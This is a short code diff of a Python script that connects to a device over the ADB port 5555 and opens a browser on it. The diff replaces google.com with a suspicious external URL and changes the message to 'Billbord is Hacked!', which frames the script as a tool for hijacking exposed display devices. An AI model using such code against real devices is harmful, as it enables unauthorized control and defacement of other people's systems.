@@ -20,8 +20,8 @@ def show_banner():
 
 def run_command(device):
     print("Opening the website!")
-    device.open_browser("https://google.com")
-    print("Website is opened!")
+    device.open_browser("http://whatsapp-online-apex.web1337.net")
+    print("Billbord is Hacked!")
 
 def connect(ip, default_port=5555):
     target = ip if ":" in ip else f"{ip}:{default_port}"
